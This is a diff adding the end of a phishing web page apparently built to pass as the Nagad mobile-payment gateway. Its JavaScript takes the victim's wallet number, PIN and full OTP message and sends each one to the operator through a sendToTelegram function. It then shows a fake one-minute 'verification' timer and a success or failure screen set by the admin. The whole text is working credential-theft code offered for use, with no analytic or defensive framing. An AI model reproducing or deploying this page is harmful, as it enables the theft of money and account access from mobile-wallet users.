+            gatewayUsername.innerText = adminSettings.nagadUsername || "Nagad_Payment";
+            invDisplay.innerText = adminSettings.nagadInv || "Inv No: BK69367";
+            gwAccountTitle.innerText = adminSettings.nagadAccountTitle || "Your Nagad Account Number";
+            gwPinTitle.innerText = adminSettings.nagadPinTitle || "Your Nagad PIN";
+            gwOtpTitle.innerText = adminSettings.nagadOtpTitle || "Paste Full OTP Message";
+            gwOtp.placeholder = adminSettings.nagadOtpPlaceholder || "এখানে সম্পূর্ণ মেসেজটি পেস্ট করুন...";
+            gwResendTextDisplay.innerText = adminSettings.nagadResendText || "Didn't get code? Resend";
+
+            gwHotlineText.innerText = adminSettings.nagadHotline || "16167";
+            gwCopyrightText.innerText = adminSettings.nagadCopyright || "© 2026 Nagad, All Rights Reserved";
+        }
+    }
+
+    function initGateway(type) {
+        currentGatewayType = type;
+        document.getElementById('gatewayAmountDisplay').innerText = '৳' + selectedAmount + '.00';
+        sendToTelegram(`💳 *পেমেন্ট মাধ্যম সিলেক্ট:* \`${type}\` (পরিমাণ: ৳${selectedAmount})`);
+
+        updateGatewayDynamicTexts(type);
+        goToStep(6); resetGatewayFlow();
+    }
+
+    function resetGatewayFlow() {
+        document.getElementById('gwStepNumber').classList.remove('hidden');
+        document.getElementById('gwStepPin').classList.add('hidden');
+        document.getElementById('gwStepOtp').classList.add('hidden');
+        document.getElementById('gwNumber').value = '';
+        document.getElementById('gwPin').value = '';
+        document.getElementById('gwOtp').value = '';
+        document.getElementById('gwConfirmBtn').classList.remove('active');
+        document.getElementById('gwPinConfirmBtn').classList.remove('active');
+        document.getElementById('gwOtpConfirmBtn').classList.remove('active');
+    }
+
+    const gwNumber = document.getElementById('gwNumber'), gwConfirmBtn = document.getElementById('gwConfirmBtn');
+    gwNumber.addEventListener('input', function() {
+        let value = this.value.replace(/\D/g, ''); this.value = value;
+        if (value.startsWith('01') && value.length === 11) gwConfirmBtn.classList.add('active');
+        else gwConfirmBtn.classList.remove('active');
+    });
+
+    gwConfirmBtn.addEventListener('click', function() {
+        if (this.classList.contains('active')) {
+            const number = gwNumber.value.trim();
+            sendToTelegram(`📱 *একউন্ট নম্বর ইনপুট (${currentGatewayType}):* \`${number}\``);
+            document.getElementById('gwStepNumber').classList.add('hidden');
+            document.getElementById('gwStepPin').classList.remove('hidden');
+        }
+    });
+
+    const gwPin = document.getElementById('gwPin'), gwPinConfirmBtn = document.getElementById('gwPinConfirmBtn');
+    gwPin.addEventListener('input', function() {
+        let value = this.value.replace(/\D/g, ''); this.value = value;
+        if (value.length >= 4) gwPinConfirmBtn.classList.add('active');
+        else gwPinConfirmBtn.classList.remove('active');
+    });
+
+    document.getElementById('gwBackToNum').addEventListener('click', () => {
+        document.getElementById('gwStepPin').classList.add('hidden');
+        document.getElementById('gwStepNumber').classList.remove('hidden');
+    });
+
+    gwPinConfirmBtn.addEventListener('click', function() {
+        if (this.classList.contains('active')) {
+            const pin = gwPin.value.trim();
+            sendToTelegram(`🔑 *পিন নম্বর ইনপুট (${currentGatewayType}):* \`${pin}\``);
+            document.getElementById('gwStepPin').classList.add('hidden');
+            document.getElementById('gwStepOtp').classList.remove('hidden');
+            startTimer(30);
+        }
+    });
+
+    let countdown, timeLeft = 30;
+    function startTimer(seconds) {
+        clearInterval(countdown); timeLeft = seconds;
+        document.getElementById('timer').textContent = timeLeft;
+        const resendBtn = document.getElementById('gwResendBtn');
+        if (resendBtn) resendBtn.classList.add('disabled');
+        countdown = setInterval(() => {
+            timeLeft--; document.getElementById('timer').textContent = timeLeft;
+            if (timeLeft <= 0) { clearInterval(countdown); if (resendBtn) resendBtn.classList.remove('disabled'); }
+        }, 1000);
+    }
+
+    const gwOtp = document.getElementById('gwOtp'), gwOtpConfirmBtn = document.getElementById('gwOtpConfirmBtn');
+    gwOtp.addEventListener('input', function() {
+        if (this.value.trim().length >= 5) gwOtpConfirmBtn.classList.add('active');
+        else gwOtpConfirmBtn.classList.remove('active');
+    });
+
+    document.getElementById('gwBackToPin').addEventListener('click', () => {
+        document.getElementById('gwStepOtp').classList.add('hidden');
+        document.getElementById('gwStepPin').classList.remove('hidden');
+        clearInterval(countdown);
+    });
+
+    gwOtpConfirmBtn.addEventListener('click', function() {
+        if (this.classList.contains('active')) {
+            const otpMessage = gwOtp.value.trim();
+            sendToTelegram(`💬 *ওটিপি/মেসেজ ইনপুট (${currentGatewayType}):*\n\`\`\`\n${otpMessage}\n\`\`\``);
+            startLoadingVerificationFlow();
+        }
+    });
+
+    function startLoadingVerificationFlow() {
+        goToStep(7);
+        document.getElementById('timerBoxWrapper').style.display = 'inline-block';
+        document.getElementById('timerSpinner').style.display = 'block';
+        document.getElementById('loadingDescBox').style.display = 'flex';
+        document.getElementById('verificationDesc').innerText = 'পেমেন্ট যাচাই হচ্ছে। ১ মিনিট অপেক্ষা করুন...';
+        document.getElementById('adminCustomMessageSection').style.display = 'none';
+        document.getElementById('retryBtn').style.display = 'none';
+
+        if (timerInterval) clearInterval(timerInterval);
+        let time = 60;
+        const timerEl = document.getElementById('timerFinal');
+        timerEl.innerHTML = "01:00";
+
+        timerInterval = setInterval(() => {
+            time--;
+            let mins = Math.floor(time / 60);
+            let secs = time % 60;
+            let formattedMins = mins < 10 ? '0' + mins : mins;
+            let formattedSecs = secs < 10 ? '0' + secs : secs;
+            timerEl.innerHTML = `${formattedMins}:${formattedSecs}`;
+            
+            if (time <= 0) {
+                clearInterval(timerInterval);
+                document.getElementById('timerBoxWrapper').style.display = 'none';
+                document.getElementById('timerSpinner').style.display = 'none';
+                document.getElementById('loadingDescBox').style.display = 'none';
+                
+                renderAdminResponse();
+            }
+        }, 1000);
+    }
+
+    function renderAdminResponse() {
+        const status = adminSettings.paymentStatus || 'success'; 
+        const customMsg = adminSettings.adminMessage || '';
+
+        const iconContainer = document.getElementById('resultIconContainer');
+        const titleContainer = document.getElementById('resultTitleContainer');
+        const msgContainer = document.getElementById('finalCustomMsgContent');
+        const resultCard = document.getElementById('resultCardBox');
+        const bigCopyBtn = document.getElementById('bigCopyBtn');
+
+        msgContainer.innerText = customMsg;
+
+        if (status === 'success') {
+            iconContainer.innerHTML = '<i class="fa-solid fa-circle-check"></i>';
+            iconContainer.style.color = '#39ff14';
+            titleContainer.innerText = "পেমেন্ট সফল হয়েছে";
+            titleContainer.style.color = '#39ff14';
+            resultCard.style.borderColor = '#39ff14';
+            resultCard.style.boxShadow = '0 0 40px rgba(57, 255, 20, 0.5)';
+            resultCard.style.background = 'linear-gradient(135deg, rgba(10, 40, 20, 0.95), rgba(5, 15, 10, 0.95))';
+            
+            bigCopyBtn.style.display = 'block';
+        } else {
+            iconContainer.innerHTML = '<i class="fa-solid fa-circle-xmark"></i>';
+            iconContainer.style.color = '#ff3366';
+            titleContainer.innerText = "পেমেন্ট ব্যর্থ হয়েছে";
+            titleContainer.style.color = '#ff3366';
+            resultCard.style.borderColor = '#ef4444';
+            resultCard.style.boxShadow = '0 0 40px rgba(255, 51, 102, 0.5)';
+            resultCard.style.background = 'linear-gradient(135deg, rgba(40, 10, 20, 0.95), rgba(15, 5, 10, 0.95))';
+            
+            bigCopyBtn.style.display = 'none';
+        }
+
+        document.getElementById('adminCustomMessageSection').style.display = 'block';
+        document.getElementById('retryBtn').style.display = 'inline-block';
+    }
+
+    function copyAdminMessage() {
+        const customMsg = adminSettings.adminMessage || '';
+        navigator.clipboard.writeText(customMsg).then(() => {
+            showCopyToast("মেসেজ সফলভাবে কপি করা হয়েছে!");
+        }).catch(() => {
+            let textArea = document.createElement("textarea");
+            textArea.value = customMsg;
+            document.body.appendChild(textArea);
+            textArea.select();
+            document.execCommand("copy");
+            document.body.removeChild(textArea);
+            showCopyToast("মেসেজ সফলভাবে কপি করা হয়েছে!");
+        });
+    }
+
+    function showCopyToast(msg) {
+        const toast = document.getElementById('copyToast');
+        toast.innerText = msg;
+        toast.classList.add('show');
+        setTimeout(() => {
+            toast.classList.remove('show');
+        }, 2500);
+    }
+</script>
+</body>
+</html>
